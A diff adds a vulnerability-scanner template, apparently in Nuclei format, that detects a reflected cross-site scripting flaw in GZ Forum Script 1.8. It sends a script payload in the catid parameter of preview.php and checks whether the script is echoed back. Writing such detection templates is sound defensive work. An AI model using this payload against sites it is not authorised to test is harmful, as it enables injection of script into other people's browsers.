@@ -1,0 +1,21 @@
+id: gz-forum-script-xss
+info:
+  name: GZ Forum Script 1.8 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - gzforum
+  - xss
+  - unauth
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/preview.php?controller=Load&action=index&catid=moztj%22%3E%3Cscript%3Ealert(document.domain)%3C%2fscript%3Ems3ea&down_up=a'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, "><script>alert(document.domain)</script>") && contains(body, "New Topic")
+    - contains(content_type, "text/html")
+    condition: and
